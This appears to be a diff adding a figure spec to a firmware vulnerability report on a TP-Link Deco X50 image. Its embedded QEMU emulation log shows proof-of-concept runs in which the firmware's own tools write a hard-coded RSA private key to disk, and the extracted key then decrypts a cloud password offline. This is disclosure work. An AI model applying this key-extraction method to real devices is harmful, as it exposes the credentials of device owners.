@@ -1,0 +1,25 @@
+{
+ "output": "/home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TP-Link/Deco_X50_X50_3.0_V3_MT7981__B16-30/image/5_emulation.png",
+ "lang": "text",
+ "start_line": 1,
+ "hl_lines": [
+  [
+   19,
+   27
+  ],
+  [
+   30,
+   34
+  ],
+  [
+   36,
+   42
+  ],
+  [
+   43,
+   46
+  ]
+ ],
+ "title": "Full-system emulation (qemu-system-aarch64, vendor rootfs as initramfs): firmware's own lua + openssl decrypt the blob and write the hard-coded key to /etc/tmp_private_key.pem",
+ "code": "$ qemu-system-aarch64 -machine virt,gic-version=2 -cpu cortex-a53 -m 768M -smp 2 -accel tcg,thread=multi -kernel\n      Image-virt -initrd initrd.gz -append 'console=ttyAMA0,115200 earlycon=pl011,0x9000000 rdinit=/init loglevel=7\n      panic=0' -display none -monitor none -no-reboot -serial file:emu_out/console.log -serial\n      file:emu_out/observer.log -netdev user,id=nic,restrict=on,ipv6=off,hostfwd=tcp:127.0.0.1:54973-10.0.2.15:80,host\n      fwd=tcp:127.0.0.1:51595-10.0.2.15:443 -device virtio-net-pci,netdev=nic -device virtio-rng-pci\n# (complete command, poc/emu/fullsystem_run/run.json: start 2026-12-28T21:45:39+08:00, elapsed 83.08 s, stopped:\n      guest PoC marker seen)\n\n# poc/emu/run_vm.py <work> <out>  (boots the image once, stops QEMU when the guest prints its marker)\n\n# console.log (ttyAMA0):\n195:== lab: exec /sbin/init (firmware) ==\n196:[    4.546781] init: Console is alive\n207:[    9.184922] procd: - init -\n1605:[   76.561010] S99zzzzboot_don (8000): drop_caches: 3\n\n# observer.log (ttyAMA1, guest script poc/emu/observe):\n=== LAB PoC start; uptime76.82 33.29; /tmp/dut_bootdone (firmware end-of-boot marker): present ===\n--- TCP/UDP listeners (firmware netstat):\ntcp        0      0 127.0.0.1:20003         0.0.0.0:*               LISTEN      7924/uhttpd\ntcp        0      0 127.0.0.1:20002         0.0.0.0:*               LISTEN      3869/tmpsvr\ntcp        0      0 0.0.0.0:443             0.0.0.0:*               LISTEN      6132/uhttpd\ntcp        0      0 0.0.0.0:80              0.0.0.0:*               LISTEN      6132/uhttpd\ntcp        0      0 :::443                  :::*                    LISTEN      6132/uhttpd\ntcp        0      0 :::80                   :::*                    LISTEN      6132/uhttpd\nudp        0      0 0.0.0.0:20002           0.0.0.0:*                           3869/tmpsvr\n--- uhttpd pid 7924; cwd=/; cmd: /usr/sbin/uhttpd -f -p 127.0.0.1:20003 -D -h /var/firmwares \n--- HTTP dispatcher on plain TCP/80 from inside the guest:\nwget: server returned error: HTTP/1.1 403 Forbidden\n=== LAB PoC 1: device-side decryption with firmware tools only (cwd=/, as for uhttpd) ===\nbefore the call: ls: /etc/tmp_private_key.pem: No such file or directory\ntmp_handle_string() returned      : TGFiLURlY28tQ2xvdWQtUHcjMjAyNA==\nreturned value, base64-decoded    : Lab-Deco-Cloud-Pw#2024\nafter the call : -rw-r--r--    1 root     root             0 Dec 28 13:46 /etc/tmp_private_key.pem\n--- key material the module wrote to /etc/tmp_private_key.pem while decrypting (dumped by a 50 ms poller):\n-----BEGIN RSA PRIVATE KEY-----\nMIIEpAIBAAKCAQEAwl9IoJBfkDjORrwnFkE8+gykYmjyOU9XjLaglwX0kDvSsGWk\n[... 27 lines in total ...]\n-----END RSA PRIVATE KEY-----\nsha256 of the runtime key file: 8b1ea6a396f594b5656e059a289e9183b915ec9787099268679f3e5237aabd21\n--- firmware openssl on the dumped runtime key: OpenSSL 1.0.2d 9 Jul 2015\nRSA key ok\n=== LAB PoC 2: attacker, offline: firmware openssl + the extracted key ===\nciphertext blob: 256 bytes; plaintext:\nLab-Deco-Cloud-Pw#2024\n=== LAB PoC done ===\n"
+}
